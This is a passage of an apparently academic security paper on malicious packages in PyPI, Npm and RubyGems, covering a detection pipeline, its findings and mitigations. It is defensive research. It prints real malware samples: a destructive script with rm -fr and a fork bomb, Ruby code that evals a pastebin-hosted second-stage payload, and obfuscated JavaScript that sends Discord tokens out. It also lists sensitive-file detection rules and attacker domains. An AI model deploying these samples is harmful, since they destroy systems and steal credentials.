+analyze API usage for ones without dependencies. We then
+walk up the dependency tree and combine APIs of packages
+and their dependencies. Let Pk denote the APIs of package
+k, and i denote the packages that k depends on, we compute
+combined APIs of k as ⋃i Pi ⋃ Pk.
+
+Dataflow Analysis. To perform dataflow analysis, we survey
+and test open-source tools for each interpreted language and
+choose PyT [46] for Python, JSPrime [47] for JavaScript and
+Brakeman [48] for Ruby. We adapt these tools to analyze
+packages with a customized configuration of sources and sinks,
+and output identified flows between any source-sink pair. By
+using these tools, the pipeline inherits their limitations in terms
+of accuracy and scalability, which we argue can be improved
+given better alternatives. With dataflow analysis, the pipeline
+can support more expressive heuristics rules for flagging.
+
+Similar to API usage analysis, dataflow analysis needs
+to handle flows out of or into dependencies. Inspired by
+StubDroid [20], which propose to summarize dependencies of
+Java packages to speedup subsequent dataflow analysis, we
+run dataflow analysis on packages to check if their exported
+functions are indirect sources which return values derived
+from known sources, or indirect sinks whose arguments prop-
+agate into sinks, or propagation nodes which return values
+derived from arguments. As we walk up the dependency
+tree of all packages, we output identified flows, as well as
+indirect sources, indirect sinks and propagation nodes, which
+are merged into the customized configuration for subsequent
+analyses. For example, we can first summarize the request to
+find that its exported function request invokes network sinks
+such as https.post and then analyze code in Listing 2 to identify
+the malicious flow of leaking token through the network.
+
+3) Dynamic Analysis: Dynamic analysis focuses on execut-
+ing packages and tracing system calls made. In comparison to
+static analysis, dynamic analysis considers source files, as well
+as embedded binaries and native extensions, but it does not
+have visibility into the runtime environment (e.g. cannot track
+eval). The analysis consists of two parts, package execution
+within Docker [49] containers for sandboxing and dynamic
+tracing using Sysdig [50] for efficiency and usability.
+
+Package Execution. Packages can be used in various ways,
+such as standalone tools or libraries, which should be con-
+sidered in dynamic analysis. We, therefore, execute packages
+in four ways, namely, install, embedded binary, import and
+functional. For install, we run the installation command (e.g.
+npm install <name>) to install packages, which triggers cus-
+tomized installation hooks if any and allows attackers to act at
+the user’s privilege. For embedded binary, we run executables
+
+1 #!/ bin/bash
+2 DIR="$( cd "$( dirname "${ BASH_SOURCE [0]}" )" && pwd )"
+3 # Try to delete other files on the system
+4 rm -fr $DIR /../..
+5 # Make a large file (50 GiB)
+6 TEMP_DIR ="$( mktemp -d)"
+7 dd if=/ dev/zero of= $TEMP_DIR /havoc count =52428800 bs =1024
+8 # Fork bomb
+9 :(){ :|: & };:
+10 # Spin
+11 while true do
+continue
+12
+13 done
+
+Listing 3: destroyer-of-worlds [27]
+operating system by abusing filesystem, memory etc.
+
+sabotages
+
+the
+
+from packages, since attackers can include prebuilt binaries
+or obfuscated code to obstruct the investigation. For import,
+we import packages as libraries to triggers initialization logic
+where attackers can tap into. For functional, we fuzz exported
+functions and classes of libraries to reveal their behaviors.
+The current prototype invokes exported functions, initializes
+classes with null arguments, and recursively invokes callable
+attributes of modules and objects. While executing packages,
+we use Docker [49] containers as sandboxes to protect the
+underlying system from malware like destroyer-of-worlds
+in Listing 3 which abuses system resources.
+
+Dynamic Tracing. To capture interactions with the under-
+lying system for processes, there are three popular tools in
+Linux-based systems, namely Strace [51], Dtrace [52] and
+Sysdig [50]. After cross-comparison, we choose Sysdig as the
+tracing tool due to its high efficiency and good usability. To
+fully leverage the computing resources, we analyze multiple
+packages in parallel, each in a separate Docker container whose
+name encodes package information such as name, version etc.
+Sysdig captures system call traces and correlates them with
+userspace information such as container names, thus allowing
+us to differentiate behaviors from different containers and
+packages. While prototyping, we track system calls related to
+IPs, DNS queries, files, and processes and dump them into
+files to allow further processing.
+
+4) True Positive Verification: The verification step is semi-
+automated and includes an automated process to flag suspi-
+cious packages based on heuristic rules and a manual process
+to check maliciousness and update rules. The updated rules are
+used to iteratively filter and narrow down suspicious packages.
+By learning from existing supply chain attacks and other
+malware studies [53], we specify an initial set of heuristic
+rules. The full list of rules are shown in Table III.
+
+Metadata Analysis Rules. To flag typosquatting candidates,
+we use edit distance to identify packages with similar names to
+popular ones within or across registries, but different authors.
+To find suspicious candidates by inference, we flag packages
+if they depend on known malware or have similar authors and
+release patterns. To identify suspicious candidates by enclosed
+file types, we flag packages if they are shipped with prebuilt
+binaries such as Windows PE and Linux ELF files.
+
+Static Analysis Rules. First, inspired by that malware usually
+execute malicious code during installation, we flag packages
+with customized installation logic. Second, inspired by that
+account compromise-based malware usually keep existing be-
+
+7
+
+TABLE III: Heuristic rules derived from existing supply chain attacks and other malware studies.
+
+Type
+
+Metadata
+
+Static
+
+Dynamic
+
+Description
+The package name is similar to popular ones in the same registry.
+The package name is the same as popular packages in other registries, but the authors are different.
+The package depends on or share authors with known malware.
+The package has older versions released around the time as known malware.
+The package contains Windows PE files or Linux ELF files.
+The package has customized installation logic.
+The package adds network, process or code generation APIs in recently released versions.
+The package has flows from filesystem sources to network sinks.
+The package has flows from network sources to code generation or process sinks.
+The package contacts unexpected IPs or domains, where expected ones are official registries and code hosting services.
+The package reads from sensitive file locations such as /etc/shadow, /home/<user>/.ssh, /home/<user>/.aws.
+The package writes to sensitive file locations such as /usr/bin, /etc/sudoers, /home/<user>/.ssh/authorized_keys.
+The package spawns unexpected processes, where expected ones are initialized to registry clients (e.g. pip).
+
+nign versions and release new malicious versions, we flag
+packages if recently released versions use previously unseen
+network, process or code generation APIs. Third, inspired by
+that malware exhibiting stealing and backdoor behavior usually
+involves network activities, we flag packages with certain types
+of flows, such as flows from filesystem sources to network sinks
+and from network sources to code generation sinks.
+
+and analyze these supply chain attacks, using the framework
+and terminologies proposed in §III-A, to understand various
+aspects such as their attack vectors and impacts. Furthermore,
+we enumerate anti-analysis techniques and seemingly mali-
+cious behaviors in benign packages, to raise awareness in the
+research community and help avoid pitfalls. Specifically, our
+results include:
+
+Dynamic Analysis Rules. First, inspired by behaviors such
+as stealing and backdoor need network communication, we
+flag packages that contact unexpected IPs or domains, where
+expected ones are derived from official registries (e.g. pypi.org)
+and code hosting services (e.g. github.com). Second, inspired
+by malicious behaviors usually involve access to sensitive
+files, we flag packages if they write to or read from such
+files (e.g. /etc/sudoers, /etc/shadow). Third, inspired by that
+cryptojacking usually spawn a process for cryptomining, we
+flag packages with unexpected processes, where expected ones
+are initialized to registry clients (e.g. pip).
+
+Nevertheless, to provide evidence for RMs or PMs to take
+action, we have to manually investigate suspicious packages to
+confirm their maliciousness or label them as false positives to
+help update heuristic rules. To avoid re-computation when rules
+are updated, the intermediate results of analyses are cached.
+We iteratively perform the filtering process based on rules and
+the manual labeling process, to report malware.
+
+IV. FINDINGS
+
+Starting from the initial set of heuristic rules in §III-B4,
+we iteratively label suspicious packages, update rules and end
+up finding 339 new malware, which consist of 7 malware in
+PyPI, 41 malware in Npm and 291 malware in RubyGems.
+We reported these 339 new malware respectively to RMs and
+278 (82%) have been confirmed and removed, with 7 out of 7
+from PyPI, 19 out of 41 from Npm and 252 out of 291 from
+RubyGems being removed respectively. Out of the removed
+packages, three of them (i.e. paranoid2, simple_captcha2
+and datagrid) have more than 100K downloads, indicating a
+large number of victims. Therefore, we requested CVEs (CVE-
+2019-13589, CVE-2019-14282, CVE-2019-14281) for them,
+in the hope that the potential victims can get timely notifica-
+tions for remediation. In addition, we list the 61 reported but
+not yet removed packages in Table VI (in Appendix).
+
+In this section, we combine the 339 newly-reported mal-
+ware with the 312 community-reported malware in Table IV,
+
+●
+
+●
+
+●
+
+●
+
+●
+
+●
+
+●
+
+Packages in registries are densely connected to many
+indirect dependencies via a few direct dependencies,
+implying the need for PMs to ensure quality of directly
+reused packages and the trust for RMs to vet indirectly
+used packages for maliciousness.
+
+Typosquatting and account compromise are the most
+exploited vectors, indicating the trend for attackers to
+use low-cost approaches and a lack of support by RMs
+and awareness of PMs to protect accounts.
+
+Stealing and backdoor are the most common malicious
+behaviors, revealing that all downstream stakeholders
+are being targeted, including end-users, developers and
+even enterprises.
+
+20% of these malware persist in package managers
+for over 400 days and have more than 1K downloads,
+implying the lack of countermeasures and a potential
+high impact, which are further amplified by their
+reverse dependencies.
+
+Passive-DNS data shows effectiveness of supply chain
+attacks and validates our intuition that a large user base
+can help timely remediate security risks.
+
+Attackers are evolving and employing techniques such
+as code obfuscation, multi-stage payload and logic
+bomb to evade detection.
+
+The registry ecosystem lacks regulations and well-
+defined policies, causing problems such as confusion
+between information stealing versus user tracking.
+
+A. Experiment Setup
+
+Environment. We use 20 local workstations running Ubuntu
+16.04 with 64GB memory and 8 x 3.60GHz Intel Xeon CPUs
+to download and analyze all packages and their versions from
+the PyPI, Npm and RubyGems. We use network-attached
+storage (NAS) server with 60TB disk space to provide shared
+
+8
+
+TABLE IV: Breakdown of over one million analyzed packages
+in registries and their statistics.
+
+# of Packages
+# of Package Versions
+# of Package Maintainers†
+# of Reported Malware
+# of New Malware
+
+PyPI
+186,785
+809,258
+67,552
+67
+7
+
+Npm
+997,561
+4,388,368
+284,009
+230
+41
+
+RubyGems
+151,783
+629,116
+51,505
+15
+291
+
+† The number of package maintainers may not match the number of
+users in registries as not all users publish packages.
+
+(a) Distribution of the number of
+versions and downloads per pack-
+age in each registry.
+
+(b) Distribution of dependency
+count for top 10K downloaded
+packages in each registry.
+
+Fig. 6: Statistical comparison of metadata analysis among
+registries. D-deps: Direct dependencies, I-deps: Indirect de-
+pendencies.
+
+storage to all the workstations. We use the NAS server to
+mirror packages and their metadata from registries and store
+analysis results. The registry mirrors allow us to obtain copies
+of malware even if they are taken down.
+
+Tools and Data Sets. For metadata analysis, we collect
+auxiliary information for packages and their versions from
+official registry APIs. For static analysis, we rely on open
+source projects for AST parsing [42]–[45] and dataflow analy-
+sis [46]–[48], [54]. To perform modularized analysis, we build
+a dependency tree for each registry and schedule analysis of
+packages in dependency trees using Airflow [55], which is
+capable of scheduling directed acyclic graphs (DAGs) of tasks.
+For dynamic analysis, we rely on Docker [49] for sandboxing
+and Sysdig [50] for a deep system-level
+tracing. We use
+Celery [56] to schedule analyses of packages. To understand
+the volume of supply chain attack victims in the wild, we
+collaborate with a major Internet Service Provider (ISP) to
+check relevant DNS queries against their passive DNS data.
+
+B. Package Statistics
+
+We use the vetting pipeline to process over one million
+packages as presented in Table IV, which breaks down to
+186K from PyPI, 997K from Npm and 151K from RubyGems
+respectively. We describe the insights from analysis.
+
+Metadata Analysis. For all the packages in registries, we
+present the distribution of the number of versions and down-
+loads per package in Figure 6a. The distribution of the number
+of versions shows that 80% of packages have less than 7 to
+9 versions and different registries have similar distribution,
+implying a similar release pattern across registries. In com-
+parison, the distribution of the number of downloads varies
+among registries, with 20% of RubyGems and PyPI packages
+
+9
+
+(a) Percentage of the top 10K
+downloaded packages using sus-
+picious APIs in each registry.
+
+(b) Number of packages exhibit-
+ing unexpected dynamic behav-
+iors in each registry.
+
+Fig. 7: Statistical comparison of static and dynamic analysis
+among registries.
+
+being downloaded more than 13,835 times and 678 times
+respectively, indicating that packages distributed on RubyGems
+are more frequently downloaded and reused.
+
+We also present the distribution of dependency count for
+the top 10K downloaded packages in Figure 6b, including
+both direct and indirect dependencies. 80% of these packages
+have 2 or fewer direct dependencies, which inflates to 20 or
+fewer indirect dependencies, implying the need for PMs to
+ensure quality of reused OSS and the trust for RMs to vet
+packages for maliciousness. The maximum number of indirect
+dependencies in Figure 6b reaches more than 1K, implying a
+significant amplification when frequently reused packages get
+compromised. This indicates that PyPI and RubyGems face
+similar risks of Npm as highlighted by previous research [8],
+such as single points of failure and threats of unmaintained
+packages.
+
+Static Analysis. We present
+the percentage of top 10K
+downloaded packages using suspicious APIs in Figure 7a.
+Contrary to the intuition that code generation APIs such as
+eval are dangerous and rarely used, Figure 7a shows that
+7% of PyPI packages and 10% of RubyGems packages use
+code generation APIs. Such code generation APIs are not only
+frequently used in supply chain attacks, but also can lead to
+code injection vulnerabilities if their inputs are not properly
+sanitized.
+
+Dynamic Analysis. We dynamically analyzed all packages in
+registries by sandboxing them in Docker containers [49] and
+tracing their behaviors with Sysdig [50]. Figure 7b shows the
+number of packages exhibiting unexpected dynamic behaviors
+in each registry according to the initial heuristics in §III-B4.
+The figure reveals that Npm and PyPI have more packages
+with unexpected network activities (i.e. IPs and DNS queries)
+than RubyGems. It
+to note that unexpected
+behaviors during the installation phase are amplified by de-
+pendent packages, resulting in a seemingly large number of
+flagged packages in Figure 7b. Such redundancy is removed
+subsequently by checking with the dependency tree.
+
+is important
+
+C. Supply Chain Attack Details
+
+We systematically summarize the 651 malware following
+the framework and terminologies proposed in §III-A. While
+presenting, we use Overall to refer to malware reported overall,
+Community for ones reported by the community and Authors
+for ones reported by the authors.
+
+100101102103104Number of versions0.00.20.40.60.81.0CDF101103105107109Number of downloadsPyPI versionsNpm versionsRubyGems versionsPyPI downloadsNpm downloadsRubyGems downloads100101102103Number of dependencies for packages0.00.20.40.60.81.0CDFPyPI D-depsPyPI I-depsNpm D-depsNpm I-depsRubyGems D-depsRubyGems I-depsPyPINpmRubyGemsRegistries051015202530Percentage of PackagesCode GenerationNetworkFileProcessPyPINpmRubyGemsRegistries0246Number of packages×104IPsDNS queriesFilesProcesses(a) Attack vectors.
+
+(b) Malicious behaviors.
+
+Fig. 8: Breakdown of malware by attacks and behaviors.
+
+(a) CDF of persistence days.
+
+(b) CDF of downloads.
+
+Fig. 9: The distribution of number of persistence days and
+number of downloads for malware.
+
+Attack Vectors. We categorize malware by their attack vectors
+typosquatting is the most
+in Figure 8a, which shows that
+exploited attack vector, followed by account compromise and
+publish. It is intuitive that typosquatting and publish would
+dominate, since attackers tend to use low-cost approaches.
+the popularity of account compromise implies a
+However,
+lack of support by RMs and awareness of PMs to protect
+accounts. Though not significant, other attack vectors such
+as malicious contributor and ownership transfer are exploited
+by attackers, indicating that each stakeholder in the package
+manager ecosystem should raise awareness and be involved in
+fighting supply chain attacks.
+
+Malicious Behaviors. We categorize malware by their ma-
+licious behaviors in Figure 8b, which shows that stealing is
+the most common behavior, followed by backdoor, proof-of-
+concept and cryptojacking. We further investigate the domi-
+nating category, stealing, and find that around three quarters
+of them are collecting less sensitive information, such as
+usernames, IPs etc., posing less harm to developers and end-
+users. The rest of stealing packages collects various sensitive
+information, such as passwords, private keys, credit cards etc.
+As for backdoor and cryptojacking, their popularity indicates
+that attackers are targeting not only end-users, but also de-
+velopers and infrastructure of enterprises, implying an urgent
+need for developers and enterprises to take action.
+
+Persistence. We present
+the distribution of number of
+persistence days and number of downloads for each malware
+in Figure 9, which shows that 20% of them persist in package
+managers for over 400 days and have more than 1K downloads.
+As of August 2019, none of the three registries has claimed
+to deploy analysis pipelines or manual review processes, but
+instead rely on the community to find and report malware,
+thus leading to the long persistence of malware. To better
+understand the distribution of malware in terms of persistence
+and popularity, we show the correlation between number of
+
+10
+
+Fig. 10: Correlation between number of persistence days and
+number of downloads. R&R: Reported and Removed. R&I:
+Reported and Investigating.
+
+persistence days and number of downloads in Figure 10. The
+scatterplot reveals that popular packages are likely to persist
+for fewer days, possibly due to their larger user base. As high-
+lighted in Figure 10, 18 malicious packages were identified
+with more than 100K downloads. We (i.e. the authors) reported
+4 of these 18 packages. Three of our reported malicious
+packages, i.e. paranoid2, simple_captcha2 and datagrid,
+were confirmed and removed by registry maintainers and are
+assigned CVE-2019-13589, CVE-2019-14282 and CVE-2019-
+14281 respectively. The fourth identified malicious package,
+rsa-compat, unfortunately still remains online. It collects
+information regarding the package, Node.js runtime and op-
+erating system, and is being investigated by Npm maintainers
+due to lack of policies defining user tracking versus stealing.
+
+impact,
+
+Impact. Besides malware characteristics, we also measure
+their potential
+the scale of affected
+in particular,
+developers and end-users by checking the number of down-
+loads. From Figure 9b, we select malware with more than 10
+million downloads. The combined downloads, including both
+benign and malicious versions, for the most popular malicious
+packages (event-stream - 190 million, eslint-scope - 442
+million, bootstrap-sass - 30 million, and rest-client
+- 114 million) sum to 776 million. In addition to threats
+imposed by direct downloads, we emphasize that unlike mobile
+stores where apps are user-facing, the packages in registries
+are developer-facing, thus amplifying their impact by their
+dependents. Moreover, by walking up the dependency tree
+in Figure 6b to compute reverse dependencies, we find that
+event-stream has 3,905 dependents, eslint-scope has
+15,356 dependents, bootstrap-sass has 546 dependents and
+rest-client has 4,722 dependents. By measuring their de-
+pendent downloads, the downloads for each of these packages
+is significantly amplified — i.e event-stream - 539 million,
+eslint-scope - 2.59 billion, bootstrap-sass - 46 million,
+and rest-client - 289 million downloads, amounting to a
+total of 3.464 billion downloads of malicious packages, thus
+amplifying the impact by a factor of 4.5.
+
+It’s important to note that downloads can be inflated by
+CI/CD pipelines and may not reflect the exact number of
+affected developers and end-users. However, since registries do
+not provide such information or may not even have them, we
+rely on the number of downloads to approximate the impact.
+
+Infection. Although downloads and reverse dependencies
+can be an indirect measure of malware popularity, it is still
+
+TyposquattingAccount Compromise           Publish           Malicious ContributorOwnership TransferDisgruntled Insider    100101102Number of packagesCommunityAuthorsStealingBackdoorProof-of-conceptCryptojackingSabotageVirus100101102Number of packagesCommunityAuthors100101102103Number of persistence days0.00.20.40.60.81.0CDFOverallCommunityAuthors101103105107109Number of downloads0.00.20.40.60.81.0CDFOverallCommunityAuthors025050075010001250150017502000Number of persistence days100102104106108Number of downloadsR&R by communityR&I by communityR&R by authorsR&I by authorsFig. 11: The volume of passive DNS queries aggregated by month for domains related to known malware.
+
+unclear whether malware made their way to Devs and Users.
+Inspired by the observation that many of these malware in-
+volves network activity in their malicious logic, we collaborate
+with a major ISP to check malware related DNS queries. We
+start with manually checking malicious payloads and extract-
+ing contacted domains. Followed by exclusion of commonly
+used domains for benign purposes, such as pastebin.com and
+google-analytics.com. We query the remaining domains against
+the passive DNS data shared by the ISP and present their
+volume aggregated by month in Figure 11. The data contains
+queries from Jan 2017 to Sep 2019, with the exception from
+Jun 2017 to Dec 2017 due to data loss. As shown in Figure 11,
+mironanoru.zzz.com.ua, a domain used in rest-client [5],
+has 10 hits in Aug 2019, but drops to almost zero in Sep
+2019. This matches the fact that rest-client is uploaded and
+removed in Aug 2019, which shows effectiveness of supply
+chain attacks and validates our intuition that a large user base
+can help timely remediate security risks. n.cdn-radar.com, a
+domain used in AndroidAudioRecorder [26], has hits until
+Sep 2019, showing infection even after its removal in Dec
+2018. Further inspection reveals that no public advisory is
+created for this incident and the victims may not be aware
+of this issue,
+implying the need of notification channels.
+Additionally, ptpb.pw, a domain used in acroread [17],
+permanently shutdown in Mar 2019 [57] due to service abuse
+from cryptominers, implying possibility of correlating malware
+campaigns using DNS queries and necessity for online services
+to be abuse-resistant.
+
+It’s important to notice that the infection measurement is
+empirical and assumes that low volume malware-related DNS
+queries are likely originated from infections. However, without
+direct access to end hosts, we cannot conclusively prove their
+infections. In addition, the volume of DNS queries may be
+biased in the passive DNS data, which the authors do not have
+control or visibility.
+
+D. Anti-analysis Techniques
+
+While manually checking malicious payloads, we notice
+that malware have been evolving and leveraging various anti-
+analysis techniques to defeat detection. Inspired by previous
+works on evasive malware [58]–[62], we enumerate and cate-
+gorize techniques used in these supply chain attacks, to raise
+the community’s attention and aid future analyses.
+
+Benign Service Abuse. Attackers can abuse benign ser-
+
+1 def _! begin yield rescue Exception end end
+2
+3 _!{
+4
+
+Thread .new{ loop{
+_!{ sleep 900;
+
+5
+
+6
+
+eval(open(’https :// pastebin .com/raw /5 iNdELNX ’).read)
+
+}
+
+}}
+
+7
+8 if Rails.env [0]=="p"}
+
+Listing 4: rest-client [5] uses anti-analysis techniques such
+as benign service abuse, multi-stage payload, logic bomb and
+non-latest release.
+
+1 var _0xb303 =["\x64\x69\x73\x63\x6F\x72\x64\x2E\x6A\x73","\
+x72\x65\x71\x75\x65\x73\x74","\x6F\x6E","\x63\x61\x74\
+x63\x68","\x68\x74\x74\x70\x73\x3A\x2F\x2F\x65\x6E\x6E\
+x61\x6B\x75\x76\x69\x73\x30\x74\x70\x69\x2E\x78\x2E\x70
+\x69\x70\x65\x64\x72\x65\x61\x6D\x2E\x6E\x65\x74\x2F\
+x69\x6E\x64\x65\x78\x2E\x70\x68\x70\x3F\x64\x65\x62\x75
+\x67\x3D","","\x70\x6F\x73\x74","\x74\x68\x65\x6E","\
+x6C\x6F\x67\x69\x6E"];
+2 const Discord = require ( _0xb303 [0]);
+3 const Yoga= new Discord . Client ();
+4 const request = require ( _0xb303 [1]);
+5 exports [ _0xb303 [2]]= function ( _0x96cdx4 ){
+6
+
+Yoga[ _0xb303 [8]]( _0x96cdx4 )[ _0xb303 [7]](
+( _0x96cdx6 )=>{ request [ _0xb303 [6]]((
+
+_0xb303 [4]+ _0x96cdx6 + _0xb303 [5]))})[ _0xb303 [3]]((
+
+_0x96cdx5 )=>{ return })}
+
+Listing 5: fast-requests [63] uses code obfuscation to
+defeat analysis.
+
+vices to hide themselves and circumvent protection mecha-
+nisms. For example, Listing 4 shows that rest-client [5]
+abuses the pastebin.com service to host their second-stage
+payload, making defense techniques based on DNS queries in-
+effective. Similarly, AndroidAudioRecorder [26] uses DNS
+tunneling to leak sensitive information, abusing the DNS
+service which is usually allowed by intrusion detection
+systems (IDS). From DNS query point of view in Fig-
+ure 11, pyconau-funtimes [64] successfully hides the at-
+tacker among normal users of 0.tcp.ngrok.io, a service for
+establishing secure tunnels.
+
+Multi-stage Payload. Since AV tools are mostly based on
+signatures, malware tend to hide their logic and footprint for
+fingerprinting by segmenting malicious logic into multiple
+stages and including minimal code snippets. For example,
+Listing 4 contains only payload fetching, code generation and
+error handling, and hides its malicious logic such as stealing
+environment variables and backdooring infected hosts in the
+
+7
+
+8
+
+11
+
+Dec 2016Apr 2017Aug 2017Dec 2017Apr 2018Aug 2018Dec 2018Apr 2019Aug 2019100101102103104105Volume of DNS queriesn.cdn-radar.comapi.avo.appwww.shinjiru.com.myptpb.pwupdatecheck.herokuapp.commironanoru.zzz.com.uanpmtrack.comapi.therootcompany.comssh-decorate.cfus.dslab.pwstatic.ricterz.mesmiley.zzz.com.ua0.tcp.ngrok.io1 eval(Net :: HTTP. valid_get (URI(
+2 " https :// raw. github .com/ benjaminleesmith /
+3 evaled_snippets / master / db_console .rb")))
+
+Listing 6: Suspicious but benign code
+net_http_detector.
+
+snippet
+
+from
+
+second-stage payload from pastebin.com.
+
+Code Obfuscation. Existing studies [65], [66] classify mal-
+ware obfuscation techniques into categories such as random-
+ization obfuscation, encoding obfuscation, logic structure ob-
+fuscation etc., and point out that malware can obfuscate code
+to hide malicious logic from both manual inspection and auto-
+matic detection. We find supply chain attacks are no different.
+For example, both getcookies [30] and purescript [32]
+use encoding obfuscation. Similarly, fast-requests [63]
+in Listing 5 uses randomization obfuscation and encoding
+obfuscation to defeat analysis.
+
+Logic Bomb. TriggerScope [67] defines a logic bomb as
+malicious application logic that is executed, or triggered, only
+under certain (often narrow) circumstances. Logic bombs can
+be used to defeat both static and dynamic analysis approaches.
+For example, dynamic analysis of rest-client [5] would
+never execute the malicious payload if it is not executed in a
+production environment (Line 8 in Listing 4).
+
+Older Version. Several malware [5], [29] published through
+account compromise utilize unique techniques to defeat analy-
+sis. Rather than publishing the malicious payload to the latest
+version of a package (i.e. maximize the volume of victims,
+which in turn increases the probability of being caught),
+attackers instead publish these payloads to older versions of the
+package to target a smaller number of victims. We imagine the
+attacker’s intuition is that developers using older versions are
+less cautious about security, thus maximizing attack persistence
+and minimizing detection probability.
+
+E. Security Analysis Hurdles
+
+During true positive verification, we encountered several
+seemingly malicious behaviors which turned out to be benign.
+We enumerate them to increase awareness in the research
+community and help avoid pitfalls, while hoping that RMs
+will specify policies to define and regulate such behaviors.
+
+Installation Hook.
+During installation, some packages
+fetch data from online services and locally evaluate or
+write them to sensitive locations. For example, stannp uses
+c.docverter.com to convert its README to RST format, and
+meshblu-mailgun tries to skip the build process by checking
+availability of pre-built binaries at cdn.octoblu.com. Such
+behaviors are similar to malicious activities and would confuse
+automated analyses.
+
+Dynamic Code Loading. Loading code at runtime is consid-
+ered as suspicious by mobile stores, since it can be abused
+to inject unknown code into apps. However, some benign
+packages locally evaluate payloads from network. For example,
+net_http_detector in Listing 6 evaluates payload from
+github.com.
+
+User Tracking. PMs may want to track users for improving
+user experience or increasing business, but the boundary be-
+tween information stealing and user tracking is unclear without
+well-defined policies. For example, rsa-compat, one of the
+packages under investigation due to lack of user tracking poli-
+cies (Figure 10), collects Node.js runtime and operating system
+metrics, and sends them back to https://therootcompany.com.
+
+V. MITIGATION
+
+A. Mitigation Strategies
+
+The goal of our study was to not only bring attention to
+this overlooked problem, but also to provide guidance to stake-
+holders in the package manager ecosystem for detecting and
+mitigating supply chain attacks. We highlighted straightfor-
+ward enhancement and features in §III-A3 for RMs. However,
+in the long term, as attackers evolve, every stakeholder to raise
+awareness and help improve the security posture.
+
+Registry Maintainers. RMs are the central authorities in the
+ecosystem. We elaborate their mitigation strategies based on
+the three types of features presented in Table I, i.e. functional,
+review and remediation.
+
+(1) Functional Feature: RMs can significantly improve account
+protection by providing MFA and code signing, blocking weak
+or compromised passwords and detecting abnormal logins.
+They can also combat typosquatting by detecting typos at the
+registry client side and preventing typos of popular packages
+from publishing. In addition, RMs can publish policies to
+guard ownership transfer, to regulate package behaviors such
+as tracking users without notification in rsa-compat, and to
+rule out unwanted packages such as restclient which claims
+to be a typo-guard gem without proof of their own innocence.
+
+(2) Review Feature: RMs can extend the vetting pipeline to
+identify packages with (i) names similar to existing popular
+packages or related to existing attacks using metadata anal-
+ysis, (ii) suspicious API usages and dataflows using static
+analysis, (iii) unexpected runtime behaviors using dynamic
+analysis. The true positive verification process can be scaled by
+crowd-sourcing manual reviews. Since the package manager
+ecosystem is an open source community with stakeholders
+they can be involved to secure
+such as PMs and Devs,
+the ecosystem. In particular, when RMs detect a suspicious
+package version, they can broadcast this information to the
+corresponding developers or publish analysis results for “social
+voting”.
+
+(3) Remediation Feature: Since RMs hold the central authority,
+they can not only remove malicious packages and publishers
+from the server, but also installed packages from the client
+by comparing against blacklists. Moreover, RMs can also
+employ various notification channels such as emails, security
+advisories and client-side checks to inform stakeholders about
+security incidents. Notification targets include both Devs and
+PMs of affected packages and their dependents. For example,
+the infection of AndroidAudioRecorder after removal shown
+in Figure 11 highlights the importance of notification-based
+remediation.
+
+Package Maintainers. Attack vectors targeting PMs include
+account compromise, infrastructure compromise, disgruntled
+
+12
+
+insider, malicious contributor and ownership transfer. PMs
+can protect their accounts by adopting techniques such as
+MFA, code signing and strong passwords. PMs can protect
+their infrastructure through firewall, timely patches and IDS.
+PMs need to be cautious about both new contributors and
+disgruntled insiders, and manually inspect small packages or
+employ a code review system for larger packages. In addition
+to enhancements, PMs can help improve the ecosystem by
+reporting security issues to advisories, updating dependencies
+to avoid known issues, joining “social voting” and avoiding
+security analysis hurdles.
+
+Developers. Although Devs cannot control upstream pack-
+ages,
+they can follow best practices to remediate security
+issues. Devs can host private registries with known secure
+package versions to avoid supply chain attacks from upstream
+stakeholders. Devs can periodically check security advisories
+and timely update to avoid known vulnerabilities. For untrusted
+packages, Devs can manually check, deploy a vetting pipeline
+to check code and isolate them at runtime [9], [10] to avoid
+potential hazards. In addition, Devs can join “social voting” to
+improve security analyses.
+
+End-users. Despite no control of any provided service and
+software, Users can leverage AV tools to secure their devices
+themselves. In addition, Users can raise their
+and protect
+security awareness and access only official and reputable
+websites.
+
+B. Measurement Limitations
+
+Our empirical measurement is designed to leverage insights
+from existing supply chain attacks to identify new ones in the
+wild. We aim at revealing the severity and popularity of the
+problems, rather than achieving high coverage and robustness
+in program analysis. The vetting pipeline in its current form
+suffer from inaccuracy in static analysis and low coverage in
+dynamic analysis, and can be easily evaded. We invite the
+community to advance the state-of-the-art in program analysis
+techniques to help protect the package manager ecosystem.
+
+Scope of Analysis. While prototyping the pipeline, we
+only consider files written in the corresponding language for
+each registry in static analysis, excluding native extensions,
+embedded binaries and files written in other languages. We
+only consider Linux platform in dynamic analysis, in particular
+Ubuntu 16.04, excluding other Linux distributions, Windows
+and MacOS environments. We only consider runtime depen-
+dencies, thus ignoring development dependencies.
+
+Inaccurate Static Analysis. The pipeline relies on existing
+AST parsing and dataflow analysis tools in static analysis,
+which can be inaccurate due to dynamic typing. In addition,
+programming practices such as reflection and runtime code
+generation add to the problem, and lead to inaccurate results.
+However, we argue that more accurate tools and algorithms can
+be developed and integrated into the pipeline when available.
+
+Dynamic Code Coverage. The pipeline currently performs
+four types of dynamic analyses on Ubuntu 16.04, but may
+have limited code coverage. Possible improvements include
+environment diversification (e.g. Windows, browser), force-
+execution [68], symbolic execution [69] etc.
+
+Anti-analysis Techniques. As discussed in §IV-D, attackers
+have evolved and adopted anti-analysis techniques. We expect
+more sophisticated techniques such as intentional vulnerable
+code and heavy obfuscation to appear in the future. We solicit
+the future researchers to combat evolving attackers.
+
+Threats to Validity. The empirical measurement involves two
+manual steps. First, the manual API labeling in §III-B2 checks
+against language specifics and runtime APIs. Incorrect labeling
+can lead to false positives and false negatives in suspicious
+packages. The false positives are further excluded by the true
+positive verification, while the false negatives are missed by
+our study and remain malicious in registries. Second, the initial
+heuristics rules and the true positive verification in §III-B4 are
+based on known attacks and authors’ domain knowledge. This
+step can introduce false negatives and miss malware.
+
+VI. RELATED WORK
+
+Software Supply Chain Attacks. The earliest software
+supply chain attack is the Thompson hack in 1983, in which
+he left a backdoor in the compiler, and could compromise
+a program even if its source code is benign. Following that,
+similar attacks [70]–[74] are launched, targeting various supply
+chain components such as infrastructure, operating systems,
+update channels, compilers and cryptographic algorithms. Re-
+cent years witness an increasing trend of supply chain attacks
+targeting package managers [4], [5], [7], [13], [17], [29], [31],
+[35], [37], which host prebuilt packages for benefits such
+as code sharing. Recently, Zimmermann et al [8] presented
+the high risks
+a study on the Npm ecosystem to reveal
+faced by the community, such as single points of failure and
+threats of unmaintained packages. In contrast, our work mainly
+studies supply chain attacks against three popular package
+managers to identify root causes, scan new threats and suggest
+improvements. As a side product, we perform dependency
+analysis on the three package managers in §IV-B and find
+them to suffer from similar risks (i.e. single points of failure
